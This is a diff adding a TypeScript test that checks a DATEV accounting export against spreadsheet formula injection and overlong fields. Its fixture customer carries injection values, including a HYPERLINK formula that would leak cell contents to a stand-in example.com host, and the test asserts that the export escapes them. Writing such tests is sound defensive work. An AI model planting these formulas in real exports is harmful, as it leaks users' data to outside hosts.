@@ -6,6 +6,7 @@ import { Zip } from "effect/encoding";
 import * as Amount from "#domain/Amount";
 import { CalendarDate } from "#domain/CalendarDate";
 import type { CustomerId } from "#domain/Ids";
+import { Phone } from "#domain/Phone";
 import type { Settings } from "#domain/Settings";
 import { CurrencyCode, Email } from "#domain/Text";
 import * as Corrections from "#server/Corrections";
@@ -163,6 +164,44 @@ layer(World.layer, { buildPerTest: true })("For DATEV", (test) => {
         yield* World.setRules({ bookAccounts: shared, datev });
         World.isWith(yield* Effect.flip(inquiry(Datev.debtors(january))), { rule: "debtors_not_set_up" });
       }),
+  );
+
+  test.effect("no text does anything in a spreadsheet, and none is longer for that than DATEV takes", () =>
+    Effect.gen(function* () {
+      yield* World.setRules({ bookAccounts: accounts, datev });
+      yield* operation(
+        Writer.use((writer) => writer.insert(tables.currencies).values({ code: euro, decimals: 2, rate: 1 })),
+      );
+      const { id } = yield* World.addCustomer('=HYPERLINK("https://example.com/?"&A1)', {
+        currency: euro,
+        company: `@SUM(${String.repeat(60)("1")})`,
+        email: Email.make("=1+1@example.com"),
+        phone: Phone.make("+4922112345678"),
+        address: { ...addressIn("DE"), locality: "-Köln", postcode: "50667", lines: ["=Dom+1", "+2"] },
+      });
+      const invoice = yield* work(id);
+      yield* World.onAccount(id, World.pay(invoice, "+49=1"));
+
+      const debtors = yield* rowsOf(Datev.debtors(january));
+      World.isWith(debtors.rows[0], {
+        "Name (Adressattyp Unternehmen)": `"'@SUM(${String.repeat(44)("1")}"`,
+        Kurzbezeichnung: `"'@SUM(111111111"`,
+        Straße: `"'=Dom+1"`,
+        Adresszusatz: `"'+2"`,
+        Ort: `"'-Köln"`,
+        Telefon: '"004922112345678"',
+        "E-Mail": `"'=1+1@example.com"`,
+        Ansprechpartner: `"'=HYPERLINK(""https://example.com/?""&A1)"`,
+      });
+      const batch = yield* rowsOf(Datev.batch(january));
+      const paid = Array.map(batch.rows, (row) => row["Belegfeld 1"]);
+      assert.deepStrictEqual(paid, ['"INV-1"', '"491"']);
+      const fields = Array.flatMap([...debtors.rows, ...batch.rows], Record.values);
+      assert.deepStrictEqual(
+        Array.filter(fields, (field) => /^"?[-+=@]/u.test(field)),
+        [],
+      );
+    }),
   );
 
   test.effect("documents are in an archive under the IDs by which the postings name them", () =>
